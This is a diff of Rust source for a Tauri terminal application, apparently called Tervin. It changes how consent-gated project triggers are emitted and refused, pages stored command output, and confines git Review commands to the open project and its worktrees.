@@ -1420,8 +1683,8 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
             BlockEvent::TriggerFired {
                 pane_id,
                 block_id,
-                trigger_id,
-                trigger_name,
+                trigger,
+                project,
                 line,
                 text,
             } => {
@@ -1440,37 +1703,47 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                     &triggers.compiled,
                     block_id.as_ref(),
                     line,
-                    &trigger_id,
-                    &trigger_name,
+                    &trigger.id,
+                    &trigger.name,
                     &text,
                 );
 
-                // Asked only when the trigger that matched came from the project's
-                // `.tervin/`. The answer is a comparison against a fingerprint of every
-                // file in that directory, and a match from a trigger the user wrote in
-                // Settings has no reason to pay for one — nor to be gated by an answer
-                // about somebody else's repository.
-                let project_consent = match triggers.compiled.trigger_by_id(&trigger_id) {
-                    Some(t) if t.source == block_engine::TriggerSource::Project => {
-                        state.project_consent()
+                // Asked only when the trigger that matched came from a project's
+                // `.tervin/`. A match from a trigger the user wrote in Settings has no
+                // reason to pay for it, nor to be gated by an answer about somebody else's
+                // repository.
+                let (project_consent, answers) = match &project {
+                    Some(read) if trigger.source == block_engine::TriggerSource::Project => {
+                        state.match_answer(read)
                     }
-                    _ => crate::state::Consent::Unasked,
+                    _ => (crate::state::TriggerConsent::Unasked, 0),
                 };
 
                 // Emitted synchronously, unlike the store writes above: a match is a few
                 // hundred bytes the UI already has a rail for, and a thread per match
                 // would cost more than the match did.
-                let _ = app.emit(
+                // To the pane's own window only (#330): a trigger's `run` and
+                // `start_thread` are carried out by whichever window hears this, so two
+                // windows hearing it would run them twice.
+                let _ = app.emit_to(
+                    crate::window::owner_of(state, &pane_id),
                     "trigger://fired",
                     trigger_fired_payload(
                         &triggers.compiled,
                         project_consent,
                         &pane_id,
                         block_id.as_ref(),
-                        &trigger_id,
-                        &trigger_name,
+                        &trigger,
+                        project.as_ref(),
                         line,
                         &text,
+                        || {
+                            state.note_match(crate::state::MatchedTrigger {
+                                trigger: Arc::clone(&trigger),
+                                project: project.clone(),
+                                answers,
+                            })
+                        },
                     ),
                 );
             }
@@ -1481,7 +1754,8 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                 // count is here for a surface that wants the number; the rail says one
                 // fixed sentence, because a notice per chunk carrying a different
                 // number is the same flood one layer up.
-                let _ = app.emit(
+                let _ = app.emit_to(
+                    crate::window::owner_of(state, &pane_id),
                     "trigger://suppressed",
                     serde_json::json!({ "paneId": pane_id.as_str(), "count": count }),
                 );
@@ -1539,23 +1813,36 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
 /// Mirrored by `api.TriggerFired` in TypeScript, which is checked by nothing but this
 /// doc comment and the tests below — a renamed key here compiles.
 fn withheld_payload(
-    consent: &crate::state::Consent,
+    consent: &crate::state::TriggerConsent,
     trigger: &block_engine::Trigger,
 ) -> Option<serde_json::Value> {
     let reason = match consent {
-        crate::state::Consent::Given { .. } => return None,
-        crate::state::Consent::Unasked => "unasked",
+        crate::state::TriggerConsent::Given { .. } => return None,
+        crate::state::TriggerConsent::Unasked => "unasked",
         // Told apart from never having answered, because they read differently to
         // somebody who has approved this directory once already and is watching a
         // trigger they enabled stop working.
-        crate::state::Consent::Stale { .. } => "stale",
+        crate::state::TriggerConsent::Stale { .. } => "stale",
+        // And this apart from both: nothing is left to approve, and Tervin loads the approved
+        // files by itself (`AppState::follow_approved_triggers`).
+        crate::state::TriggerConsent::OtherFiles { .. } => "other_files",
     };
     let run = trigger.run_commands().len();
     let threads = trigger.thread_starts().len();
     if run == 0 && threads == 0 {
         return None;
     }
-    Some(serde_json::json!({ "reason": reason, "run": run, "startThread": threads }))
+    // Whether the pane stays held for this match's command (#444). Only a set somebody approved
+    // may hold one: a pull that nobody has read must not stop the user's own triggers.
+    let keeps_pane = run > 0
+        && match consent {
+            crate::state::TriggerConsent::Stale { was_approved, .. } => *was_approved,
+            crate::state::TriggerConsent::OtherFiles { .. } => true,
+            _ => false,
+        };
+    Some(serde_json::json!({
+        "reason": reason, "run": run, "startThread": threads, "keepsPane": keeps_pane,
+    }))
 }
 
 /// Build the event one match produces.
@@ -1577,40 +1864,64 @@ fn withheld_payload(
 )]
 fn trigger_fired_payload(
     triggers: &block_engine::trigger::CompiledTriggers,
-    project_consent: crate::state::Consent,
+    project_consent: crate::state::TriggerConsent,
     pane_id: &PaneId,
     block_id: Option<&BlockId>,
-    trigger_id: &str,
-    trigger_name: &str,
+    matched: &block_engine::Trigger,
+    project: Option<&block_engine::ProjectRead>,
     line: Option<u32>,
     text: &str,
+    note_match: impl FnOnce() -> usize,
 ) -> serde_json::Value {
-    let trigger = triggers.trigger_by_id(trigger_id);
-    let withheld = trigger
-        .filter(|t| t.source == block_engine::TriggerSource::Project)
-        .and_then(|t| withheld_payload(&project_consent, t));
+    let trigger_id = matched.id.as_str();
+    let trigger_name = matched.name.as_str();
+    // A project's trigger is the one that matched, whatever is at its id now: the set may
+    // be another project's by the time this is read (#471). One from Settings asks for
+    // nothing the set in force no longer asks for under its id.
+    let project_trigger = matched.source == block_engine::TriggerSource::Project;
+    let now = triggers
+        .trigger_by_id(trigger_id)
+        .filter(|t| t.source == block_engine::TriggerSource::Global);
+    let withheld = project_trigger
+        .then(|| withheld_payload(&project_consent, matched))
+        .flatten();
     // The whole of the gate: a withheld match carries no command and no prompt, so
     // there is nothing for the renderer to put to Tervin Rules and nothing for it to
     // attach. Emptying the lists rather than tagging them is deliberate — a flag the
     // renderer had to remember to read would be one it could forget to.
-    let run: Vec<&str> = match withheld {
-        Some(_) => Vec::new(),
-        None => trigger.map(|t| t.run_commands()).unwrap_or_default(),
+    let run: Vec<&str> = match (withheld.is_some(), project_trigger) {
+        (true, _) => Vec::new(),
+        (false, true) => matched.run_commands(),
+        (false, false) => now
+            .filter(|now| now.run_commands() == matched.run_commands())
+            .map(|_| matched.run_commands())
+            .unwrap_or_default(),
     };
-    let start_thread: Vec<serde_json::Value> = match withheld {
-        Some(_) => Vec::new(),
-        None => trigger
-            .map(|t| t.thread_starts())
-            .unwrap_or_default()
-            .into_iter()
-            .map(|start| {
-                serde_json::json!({
-                    "prompt": start.prompt,
-                    "attachOutput": start.attach_output,
-                })
+    let threads = match (withheld.is_some(), project_trigger) {
+        (true, _) => Vec::new(),
+        (false, true) => matched.thread_starts(),
+        (false, false) => now
+            .filter(|now| now.thread_starts() == matched.thread_starts())
+            .map(|_| matched.thread_starts())
+            .unwrap_or_default(),
+    };
+    let notify = if project_trigger {
+        matched.notifies()
+    } else {
+        now.is_some_and(|t| t.notifies())
+    };
+    let start_thread: Vec<serde_json::Value> = threads
+        .into_iter()
+        .map(|start| {
+            serde_json::json!({
+                "prompt": start.prompt,
+                "attachOutput": start.attach_output,
             })
-            .collect(),
-    };
+        })
+        .collect();
+    // What the write or the launch carrying this out hands back, so the host can ask
+    // again whether it may: see `AppState::match_refusal`.
+    let matched_number = (!run.is_empty() || !start_thread.is_empty()).then(note_match);
 
     serde_json::json!({
         "paneId": pane_id.as_str(),
@@ -1619,16 +1930,20 @@ fn trigger_fired_payload(
         "triggerName": trigger_name,
         "line": line,
         "text": text,
-        // Read from the set in force for `run`'s reason, and *not* gated by
-        // `withheld`: saying so runs nothing and sends nothing, so a committed trigger
-        // that asked to say so says so under every answer about its directory. A
-        // trigger the user deleted mid-match asks for nothing, including this.
-        "notify": trigger.map(|t| t.notifies()).unwrap_or(false),
+        // Read for `run`'s reason, and *not* gated by `withheld`: saying so runs nothing
+        // and sends nothing, so a committed trigger that asked to say so says so under
+        // every answer about its directory. A trigger the user deleted mid-match asks
+        // for nothing, including this.
+        "notify": notify,
         "run": run,
         "startThread": start_thread,
         // Present and null for the ordinary match, so the renderer branches on a value
         // rather than on a key that may or may not be there.
         "withheld": withheld,
+        "match": matched_number,
+        // Beside the id, because a project trigger's id is its place in a file and every
+        // project's first trigger has the same one (#491).
+        "project": project.filter(|_| project_trigger).map(|read| read.key.as_str()),
     })
 }
 
@@ -1668,6 +1983,19 @@ fn integration_payload_with(
                 "host": host,
             });
         }
+        // Flat like `reporting` above, and for the same reason: there is no nested
+        // environment here, because nothing took the prompt anywhere. What there is
+        // instead is which mark stopped arriving, which is the whole of what the
+        // renderer branches on — the two absences cost different things and are said
+        // in different sentences.
+        PaneIntegration::Partial { missing, host } => {
+            return serde_json::json!({
+                "paneId": pane_id.as_str(),
+                "state": "partial",
+                "missing": missing,
+                "host": host,
+            });
+        }
         PaneIntegration::Entered { env, command } => ("entered", env, command),
         PaneIntegration::Unreported { env, command } => ("unreported", env, command),
     };
@@ -1692,6 +2020,36 @@ fn integration_payload_with(
     })
 }
 
+/// The code of a refusal from [`AppState::match_refusal`], which `lib/steprunner.ts` and
+/// `lib/triggers.ts` know.
+const TRIGGER_WITHHELD: &str = "trigger_withheld";
+
+/// Refuse what a trigger's match asked for where it may not be done any more.
+fn match_may(
+    state: &AppState,
+    trigger_match: Option<usize>,
+    act: crate::state::MatchAct,
+) -> Result<()> {
+    match trigger_match.and_then(|number| state.match_refusal(number, act)) {
+        Some(reason) => Err(CommandError::new(TRIGGER_WITHHELD, reason)),
+        None => Ok(()),
+    }
+}
+
+/// [`match_may`], at the moment the action is carried out: counted by the loop guard, which
+/// refuses it, by the same code and so in the rail, once the trigger fires itself again.
+fn match_acts(
+    state: &AppState,
+    trigger_match: Option<usize>,
+    act: crate::state::MatchAct,
+) -> Result<()> {
+    match_may(state, trigger_match, act)?;
+    match trigger_match.and_then(|number| state.count_match_action(number)) {
+        Some(reason) => Err(CommandError::new(TRIGGER_WITHHELD, reason)),
+        None => Ok(()),
+    }
+}
+
 /// Send user input to a pane.
 ///
 /// Deliberately synchronous: this is on the keystroke path. Routed through
@@ -1706,17 +2064,33 @@ fn integration_payload_with(
 /// write and only on success: a write that failed sent nothing, and a dispatch filed for
 /// it would be waiting to name whatever the user ran next.
 ///
-/// The cost on a keystroke is one comparison. `PendingOrigins::written_to_a_pane` returns
-/// before it takes its lock for anything that is not a whole command line with its own
-/// carriage return, which every keypress including Return itself is.
+/// `origin` is the dispatch these bytes are, as the gate's answer named it. Absent, as it is
+/// for a keystroke, the write is nobody's but the person's. `trigger_match` is the match
+/// that asked for them, as `trigger://fired` numbered it, which may not ask any more.
 #[tauri::command]
-pub fn pty_write(state: State<'_, Arc<AppState>>, pane_id: String, data: Vec<u8>) -> Result<()> {
+pub fn pty_write(
+    state: State<'_, Arc<AppState>>,
+    pane_id: String,
+    data: Vec<u8>,
+    origin: Option<u64>,
+    trigger_match: Option<usize>,
+) -> Result<()> {
     let pane = PaneId::from_external(pane_id);
+    match_acts(&state, trigger_match, crate::state::MatchAct::Run)?;
+    // The dispatch reaches the pane before the bytes do, so a command that ends before the
+    // write returns is still its own (#306).
     state
-        .pane_write(&pane, &data)
-        .map_err(|e| CommandError::new("pty_write", e))?;
-    state.origins.written_to_a_pane(pane.as_str(), &data);
-    Ok(())
+        .origins
+        .write_in_order(pane.as_str(), origin, || state.pane_write(&pane, &data))
+        .map_err(|e| CommandError::new("pty_write", e))
+}
+
+/// The step runner's write of dispatch `origin` was followed by a Block for another command
+/// (#666), so the Block that would have claimed it is recorded as unresolved. See
+/// [`crate::origin::PendingOrigins::not_run`].
+#[tauri::command]
+pub fn pty_write_not_run(state: State<'_, Arc<AppState>>, origin: u64) {
+    state.origins.not_run(origin);
 }
 
 #[tauri::command]
@@ -1735,6 +2109,8 @@ pub fn pty_resize(
 pub fn pty_close(state: State<'_, Arc<AppState>>, pane_id: String) -> Result<()> {
     let id = PaneId::from_external(pane_id);
     state.panes.write().remove(&id);
+    // The builder is gone, so no end will be reported for a command still running here.
+    state.blocks.pane_closed(id.as_str());
     state
         .pane_close(&id)
         .map_err(|e| CommandError::new("pty_close", e))
@@ -1857,6 +2233,47 @@ pub async fn block_output(state: State<'_, Arc<AppState>>, block_id: String) -> 
         )))
     })
     .await
+}
+
+/// The most lines one page of stored output holds: as many as a pane's saved history does
+/// (`serialisePane`), so a card holding one page restores as much as one read off the screen.
+const PAGE_LINES: usize = 2_000;
+
+/// The most bytes one page holds, for output whose lines are long: 2,000 lines of 500 bytes.
+const PAGE_BYTES: usize = 1024 * 1024;
+
+/// A page of a Block's stored output with its escape sequences on, for a card to draw (spec 049).
+///
+/// The page that ends at byte `before`, or the last one. Raw bytes, never JSON: the byte the
+/// page starts at, the count of lines above it and whether only the pane it ran in can draw the
+/// output (`OutputPage::pane_only`), each a little-endian `u64`, then the page.
+/// What it can read is what [`block_output`] can, and its bounds are not the caller's to set.
+#[tauri::command]
+pub async fn block_output_page(
+    state: State<'_, Arc<AppState>>,
+    block_id: String,
+    before: Option<u64>,
+) -> Result<tauri::ipc::Response> {
+    let store = state.store.clone();
+    let id = BlockId::from_external(block_id);
+    blocking(move || {
+        store
+            .read_output_page(&id, before, PAGE_LINES, PAGE_BYTES)
+            .map(page_response)
+            .map_err(CommandError::from)
+    })
+    .await
+}
+
+/// [`block_output_page`]'s answer on the wire.
+fn page_response(page: block_engine::OutputPage) -> tauri::ipc::Response {
+    let mut wire = Vec::with_capacity(24 + page.prefix.len() + page.bytes.len());
+    wire.extend_from_slice(&page.start.to_le_bytes());
+    wire.extend_from_slice(&page.lines_above.to_le_bytes());
+    wire.extend_from_slice(&u64::from(page.pane_only).to_le_bytes());
+    wire.extend_from_slice(&page.prefix);
+    wire.extend_from_slice(&page.bytes);
+    tauri::ipc::Response::new(wire)
 }
 
 #[tauri::command]
@@ -2022,6 +2439,199 @@ pub fn status_of(
     git.status(&repo).map(Some).map_err(CommandError::from)
 }
 
+/// Who git would attribute a commit in this directory to.
+///
+/// Confined the way [`git_status`]'s directory is, and by the same call: `path` is the one
+/// argument git itself does not bound, so a request naming somewhere outside the open
+/// project is refused here rather than answered about a repository that has nothing to do
+/// with the window. Absent `path` means the project root, which is what every caller asks
+/// for today.
+///
+/// Never an error for a directory with no identity in it: [`git_service::identity`] answers
+/// `None` for both fields, and the interface draws nothing rather than a name it invented.
+#[tauri::command]
+pub async fn git_identity(
+    state: State<'_, Arc<AppState>>,
+    path: Option<String>,
+) -> Result<git_service::Identity> {
+    let root = state.project_root();
+    let worktrees = state.worktree_roots();
+    blocking(move || {
+        let dir = confined_to_project(path, &root, &worktrees)?;
+        Ok(git_service::identity::identity(&dir))
+    })
+    .await
+}
+
+/// The directory Review reads, given one already confined to the project or a Thread's worktree.
+///
+/// A worktree is a checkout of the whole repository, so a directory in one is narrowed to
+/// the open project's place in it: asked about from its top, Review would show and apply what
+/// lies outside the project (#672). The place is the project's, not where the Thread started,
+/// which can be above or below it. A directory beside it, or one that is gone from the
+/// checkout, is refused rather than widened to the whole.
+pub fn review_dir(dir: PathBuf, project: &Path, worktrees: &[ThreadWorktree]) -> Result<PathBuf> {
+    let outside = || {
+        CommandError::new(
+            "outside_project",
+            format!("{} is outside the open project.", dir.display()),
+        )
+    };
+    for worktree in worktrees {
+        let Ok(top) = worktree.path.canonicalize() else {
+            continue;
+        };
+        if !dir.starts_with(&top) {
+            continue;
+        }
+        // shortcut: a checkout of a repository the project is not inside (one nested in the
+        // project, or the project switched elsewhere) is read whole, as before.
+        let Some(within) = relative_within(project, &worktree.repo) else {
+            return Ok(dir);
+        };
+        let scope = top.join(within);
+        if dir.starts_with(&scope) {
+            return Ok(dir);
+        }
+        if scope.starts_with(&dir) {
+            // The agent writes in there, and a link in the project's place leads anywhere.
+            return scope
+                .canonicalize()
+                .ok()
+                .filter(|scope| scope.starts_with(&top))
+                .ok_or_else(outside);
+        }
+        return Err(outside());
+    }
+    Ok(dir)
+}
+
+pub(crate) fn review_root(
+    requested: Option<String>,
+    project: &Path,
+    threads: &[ThreadWorktree],
+) -> Result<PathBuf> {
+    let roots: Vec<PathBuf> = threads.iter().map(|t| t.path.clone()).collect();
+    review_dir(
+        confined_to_project(requested, project, &roots)?,
+        project,
+        threads,
+    )
+}
+
+/// [`review_root`] for what only reads, which may also read a checkout the stack's partner cut
+/// (#857). It is one only where a Task of this project records that exact path, and git lists it as
+/// a worktree of the project's own repository on the branch the Task records, so it holds no
+/// objects the project does not. Nothing that writes to a checkout asks this.
+pub fn review_read_root(
+    git: &git_service::GitService,
+    board: &tervin_work::Store,
+    requested: Option<String>,
+    project: &Path,
+    threads: &[ThreadWorktree],
+) -> Result<PathBuf> {
+    let refused = match review_root(requested.clone(), project, threads) {
+        Err(e) if e.code == "outside_project" => e,
+        answer => return answer,
+    };
+    let Some(path) = requested else {
+        return Err(refused);
+    };
+    let key = crate::work::project_key(project);
+    let Some(branch) = crate::work::task_holding(board, &key, &path)?.and_then(|task| task.branch)
+    else {
+        return Err(refused);
+    };
+    let Some(repo) = git
+        .repo_root(project)
+        .filter(|repo| relative_within(project, repo).is_some())
+    else {
+        return Err(refused);
+    };
+    // A repository made in the project's place in it is another one, as one beside it is.
+    let its_own = |dir: &Path| {
+        let top = git.repo_root(dir).and_then(|top| top.canonicalize().ok());
+        top.is_some() && top == Path::new(&path).canonicalize().ok()
+    };
+    let listed = git
+        .worktrees(&repo)
+        .map_err(CommandError::from)?
+        .into_iter()
+        .any(|w| w.path == path && w.branch.as_deref() == Some(&*branch) && !w.is_current);
+    // The list says where a worktree was put; this, that it is still the one there.
+    if listed && !git.is_checkout_of(Path::new(&path), &repo) {
+        return Err(CommandError::new(
+            "outside_project",
+            format!(
+                "{path} is outside the open project, and what is there now is not the worktree git made there, so Review does not read it. Put that worktree back, then refresh Review."
+            ),
+        ));
+    }
+    if !listed {
+        use block_engine::sidecar_file::quote;
+        return Err(CommandError::new(
+            "outside_project",
+            format!(
+                "{path} is outside the open project, and git does not list it as a worktree of this project's repository on branch {branch}, so Review does not read it. If it is on another branch, switch it back. If it is a separate clone, run git fetch {at} {both} in the project, move the clone away, and run git worktree add {at} {one}. Then refresh Review.",
+                at = quote(&path),
+                both = quote(&format!("{branch}:{branch}")),
+                one = quote(&branch),
+            ),
+        ));
+    }
+    let cut = ThreadWorktree {
+        cwd: path.clone().into(),
+        path: path.clone().into(),
+        repo: repo.clone(),
+        branch,
+    };
+    let dir = review_root(Some(path.clone()), project, &[cut])?;
+    if !its_own(&dir) {
+        return Err(refused);
+    }
+    Ok(dir)
+}
+
+/// Review names files from the repository top even when the project starts below it.
+fn review_scope(git: &git_service::GitService, dir: &Path) -> Result<Option<(PathBuf, String)>> {
+    let Some(repo) = git.repo_root(dir) else {
+        return Ok(None);
+    };
+    let dir = dir.canonicalize()?;
+    let within = dir.strip_prefix(repo.canonicalize()?).map_err(|_| {
+        CommandError::new(
+            "outside_project",
+            "The project is outside the repository's working tree.",
+        )
+    })?;
+    let within = within
+        .iter()
+        .map(|part| part.to_str())
+        .collect::<Option<Vec<_>>>()
+        .ok_or("The project path is not UTF-8.")?
+        .join("/");
+    Ok(Some((repo, within)))
+}
+
+fn within_scope(within: &str, path: &str) -> Result<()> {
+    let file = Path::new(path);
+    // `components` skips an interior `.`, so check the spelling git will receive too.
+    if path
+        .split(std::path::is_separator)
+        .any(|part| matches!(part, "" | "."))
+        || file
+            .components()
+            .any(|part| !matches!(part, Component::Normal(_)))
+        || !file.starts_with(within)
+    {
+        return Err(CommandError::new(
+            "outside_project",
+            "That path is outside the open project.",
+        ));
+    }
+    Ok(())
+}
+
 /// How many untracked files [`git_diff`] reads before it stops.
 ///
 /// One `git diff --no-index` subprocess per file, so this is a bound on spawns rather
@@ -2029,7 +2639,7 @@ pub fn status_of(
 /// thousands of them before Review drew anything. Two hundred is far past the point
 /// where the changed-file tree stops being something a person reads — the inspector's
 /// footer gives up at twelve and points here — and nothing is unreachable beyond it,
-/// because asking for one path still answers for any untracked file.
+/// because asking for one path still answers for any untracked file in the project.
 const UNTRACKED_DIFF_LIMIT: usize = 200;
 
 #[tauri::command]
@@ -2039,50 +2649,66 @@ pub async fn git_diff(
     path: Option<String>,
     root: Option<String>,
 ) -> Result<Vec<FileDiff>> {
-    let git = state.git.clone();
+    let (git, board) = (state.git.clone(), state.work.clone());
     let project = state.project_root();
-    let worktrees = state.worktree_roots();
+    let threads = state.thread_worktrees();
     blocking(move || {
-        let dir = confined_to_project(root, &project, &worktrees)?;
-        let Some(repo) = git.repo_root(&dir) else {
-            return Ok(Vec::new());
-        };
-        // An untracked file is uncommitted, and every one of `git diff`'s three modes is
-        // blind to it — so the two scopes that claim to cover uncommitted work say so
-        // with the files in them. `Staged` is left alone: a file in the index is tracked
-        // by definition, and adding untracked ones there would make the scope a lie in
-        // the other direction.
-        let untracked = !matches!(mode, DiffMode::Staged);
-        match path {
-            Some(p) => {
-                let tracked = git.diff_file(&repo, mode, &p).map_err(CommandError::from)?;
-                match tracked {
-                    Some(diff) => Ok(vec![diff]),
-                    // No tracked change under that path. It is either untracked — the
-                    // route the inspector's changed-file footer takes, which promises
-                    // this exact file rather than whichever one Review had open — or it
-                    // has no change at all, and then this is empty and says so.
-                    None if untracked => Ok(git
-                        .diff_untracked(&repo, &p)
-                        .map_err(CommandError::from)?
-                        .into_iter()
-                        .collect()),
-                    None => Ok(Vec::new()),
-                }
-            }
-            None => {
-                let mut diffs = git.diff(&repo, mode).map_err(CommandError::from)?;
-                if untracked {
-                    diffs.extend(
-                        git.diff_untracked_all(&repo, UNTRACKED_DIFF_LIMIT)
-                            .map_err(CommandError::from)?,
-                    );
-                }
-                Ok(diffs)
-            }
-        }
+        let dir = review_read_root(&git, &board, root, &project, &threads)?;
+        review_diff(&git, &dir, mode, path)
     })
     .await
+}
+
+/// All of [`git_diff`] after the confinement, so a test drives real repositories.
+pub fn review_diff(
+    git: &git_service::GitService,
+    dir: &Path,
+    mode: DiffMode,
+    path: Option<String>,
+) -> Result<Vec<FileDiff>> {
+    let Some((repo, within)) = review_scope(git, dir)? else {
+        return Ok(Vec::new());
+    };
+    // An untracked file is uncommitted, and every one of `git diff`'s working-tree modes is
+    // blind to it — so the two scopes that claim to cover uncommitted work say so
+    // with the files in them. `Staged` is left alone: a file in the index is tracked
+    // by definition, and adding untracked ones there would make the scope a lie in
+    // the other direction. A range is two commits and holds nothing uncommitted.
+    let untracked = matches!(mode, DiffMode::Unstaged | DiffMode::WorkingTree);
+    match path {
+        Some(p) => {
+            within_scope(&within, &p)?;
+            let tracked = git.diff_file(&repo, mode, &p).map_err(CommandError::from)?;
+            match tracked {
+                Some(diff) => Ok(vec![diff]),
+                // No tracked change under that path. It is either untracked — the
+                // route the inspector's changed-file footer takes, which promises
+                // this exact file rather than whichever one Review had open — or it
+                // has no change at all, and then this is empty and says so.
+                None if untracked => Ok(git
+                    .diff_untracked(&repo, &p)
+                    .map_err(CommandError::from)?
+                    .into_iter()
+                    .collect()),
+                None => Ok(Vec::new()),
+            }
+        }
+        None => {
+            // Two commits are what a merge takes, and a merge is of the whole repository.
+            let within = match mode {
+                DiffMode::Range { .. } => String::new(),
+                _ => within,
+            };
+            let mut diffs = git.diff(&repo, mode, &within).map_err(CommandError::from)?;
+            if untracked {
+                diffs.extend(
+                    git.diff_untracked_all(&repo, UNTRACKED_DIFF_LIMIT, &within)
+                        .map_err(CommandError::from)?,
+                );
+            }
+            Ok(diffs)
+        }
+    }
 }
 
 #[tauri::command]
@@ -2096,12 +2722,13 @@ pub async fn git_branches(state: State<'_, Arc<AppState>>) -> Result<Vec<git_ser
     .await
 }
 
-/// The trailer Tervin writes into commits it makes itself.
+/// What the trailer of a squash Tervin made ends with (`GitService::merge_squash`), whichever
+/// runtime it names. Anyone can type it, so a row says what the message names and not who made it.
 ///
 /// Every reader of the log passes it so `Commit::external` means the same thing
 /// everywhere: a second spelling of this string would mark half the commits in one
 /// surface and none of them in another, and both would look correct.
-const TERVIN_COMMIT_MARKER: &str = "Tervin-Session:";
+pub const TERVIN_COMMIT_MARKER: &str = "@tervin.invalid>";
 
 #[tauri::command]
 pub async fn git_log(
@@ -2111,8 +2738,7 @@ pub async fn git_log(
     let git = state.git.clone();
     let root = state.project_root();
     blocking(move || match git.repo_root(&root) {
-        // Commits Tervin did not make are marked so agent and external work is
-        // never presented as the user's own.
+        // A commit that does not name Tervin is marked, so its row names its author.
         Some(repo) => git
             .log(&repo, limit.min(500), Some(TERVIN_COMMIT_MARKER))
             .map_err(CommandError::from),
@@ -2143,7 +2769,11 @@ pub async fn git_unstage(state: State<'_, Arc<AppState>>, paths: Vec<String>) ->
     .await
 }
 
-/// Apply or revert selected hunks.
+/// Apply or revert selected hunks, each named by its [`git_service::Hunk::digest`].
+///
+/// The file's diff is read again and every digest must name a hunk of it, or nothing is
+/// applied and the answer is `diff_changed`: a digest binds the file's whole content on
+/// both sides, so this refuses any file that changed since Review drew it (#156).
 ///
 /// Reverting is a destructive edit to the working tree. It is gated by a confirmation in
 /// Review and by `confined_to_project`, and deliberately **not** by Tervin Rules: the
@@ -2156,30 +2786,56 @@ pub async fn git_apply_hunks(
     state: State<'_, Arc<AppState>>,
     path: String,
     mode: DiffMode,
-    hunks: Vec<usize>,
+    hunks: Vec<String>,
     reverse: bool,
     cached: bool,
     root: Option<String>,
 ) -> Result<()> {
+    if matches!(mode, DiffMode::Range { .. }) {
+        return Err(CommandError::new(
+            "range_read_only",
+            "Changes between two commits cannot be staged or discarded.",
+        ));
+    }
     let git = state.git.clone();
     let project = state.project_root();
-    let worktrees = state.worktree_roots();
+    let threads = state.thread_worktrees();
     blocking(move || {
         // The same checkout the diff was read from. Staging a hunk against the project
         // tree because that is where this command used to look would apply an agent's
         // change to a file it never edited — the failure worth spending an argument on,
         // because git would accept it whenever the two trees are close enough.
-        let dir = confined_to_project(root, &project, &worktrees)?;
-        let Some(repo) = git.repo_root(&dir) else {
+        let dir = review_root(root, &project, &threads)?;
+        let Some((repo, within)) = review_scope(&git, &dir)? else {
             return Err(CommandError::new("no_repo", "Not a git repository."));
         };
+        within_scope(&within, &path)?;
         let diff = git
-            .diff_file(&repo, mode, &path)
+            .diff_file(&repo, mode.clone(), &path)
             .map_err(CommandError::from)?
             .ok_or_else(|| CommandError::new("no_diff", "That file has no diff any more."))?;
-        let patch = diff
-            .patch_for_hunks(&hunks)
-            .ok_or_else(|| CommandError::new("no_hunks", "No applicable hunks were selected."))?;
+        let selected = diff.select(&hunks).ok_or_else(|| {
+            CommandError::new(
+                "diff_changed",
+                "The file changed after Review read it, so nothing was applied.",
+            )
+        })?;
+        let patch = diff.patch_for_hunks(&selected, reverse).ok_or_else(|| {
+            if selected.is_empty() {
+                CommandError::new("no_hunks", "No applicable hunks were selected.")
+            } else {
+                CommandError::new(
+                    "whole_file",
+                    "This change also renames or copies the file, which one hunk cannot carry. Accept or reject the whole file.",
+                )
+            }
+        })?;
+        // A Reject edits the working tree, which the unstaged and whole diffs end at (#589).
+        if reverse && !cached && mode != DiffMode::Staged {
+            return git
+                .reject_hunks(&repo, &diff, &selected, &patch)
+                .map_err(CommandError::from);
+        }
         git.apply_patch(&repo, &patch, reverse, cached)
             .map_err(CommandError::from)
     })
@@ -2197,6 +2853,11 @@ pub struct ThreadClaim {
     pub runtime_name: String,
     /// RFC3339, when Tervin recorded the change.
     pub ts: String,
+    /// The key of the Task on this project's board whose Thread this is, if one is.
+    pub task_key: Option<String>,
+    /// The Role that Task holds now: its current assignment, not who made the change.
+    pub role_name: Option<String>,
+    pub role_colour: Option<String>,
 }
 
 /// Who changed one file, and who else did.
@@ -2244,15 +2905,18 @@ pub async fn review_attribution(
     root: Option<String>,
 ) -> Result<Vec<PathAttribution>> {
     let store = state.store.clone();
+    let board = state.work.clone();
     let git = state.git.clone();
     let project = state.project_root();
-    let worktrees = state.worktree_roots();
+    let threads = state.thread_worktrees();
     // Resolved before the hop onto the blocking pool: the registry is a lock in this
     // process, and holding it across a thread boundary would put every Thread launch
     // behind a Review refresh.
     let names = runtime_display_names(&state.agents.read());
+    let running = crate::work::running_names(&state.threads);
     blocking(move || {
-        let dir = confined_to_project(root, &project, &worktrees)?;
+        // Every tree Review draws, so a partner's is told from one no agent changed.
+        let dir = review_read_root(&git, &board, root, &project, &threads)?;
         // Review shows one working tree, so a repository is what makes any of these
         // claims addressable. Without one there is no diff to attribute.
         let Some(repo) = git.repo_root(&dir) else {
@@ -2261,7 +2925,773 @@ pub async fn review_attribution(
         let rows = store
             .file_attributions(ATTRIBUTION_EVENTS)
             .map_err(CommandError::from)?;
-        Ok(attribute_paths(&repo, rows, &names))
+        let mut claims = attribute_paths(&repo, rows, &names, &running);
+        let key = crate::work::project_key(&project);
+        let tasks = board
+            .tasks(&tervin_work::TaskFilter {
+                project_root: Some(key.clone()),
+                include_archived: true,
+                ..Default::default()
+            })
+            .map_err(|e| CommandError::new("board_unreadable", e))?;
+        let roles = board
+            .roles(&key)
+            .map_err(|e| CommandError::new("board_unreadable", e))?;
+        name_claims_by_task(&mut claims, &tasks, &roles);
+        Ok(claims)
+    })
+    .await
+}
+
+/// Which files more than one live checkout of this project changed (spec 013 US1). It takes
+/// no path: the host's project and the worktrees it holds are all it reads.
+#[tauri::command]
+pub async fn overlap_report(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::review_git::OverlapReport> {
+    let seen = crate::review_git::Seen::of(&state);
+    let (git, board, project) = (state.git.clone(), state.work.clone(), state.project_root());
+    blocking(move || crate::review_git::overlap(&git, &board, &project, &seen)).await
+}
+
+/// What is unmerged in every checkout of this project, and every merge or rebase left
+/// partway in one (spec 013 US1).
+#[tauri::command]
+pub async fn git_conflicts(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::review_git::ConflictReport> {
+    let seen = crate::review_git::Seen::of(&state);
+    let (git, board, project) = (state.git.clone(), state.work.clone(), state.project_root());
+    blocking(move || crate::review_git::conflicts(&git, &board, &project, &seen)).await
+}
+
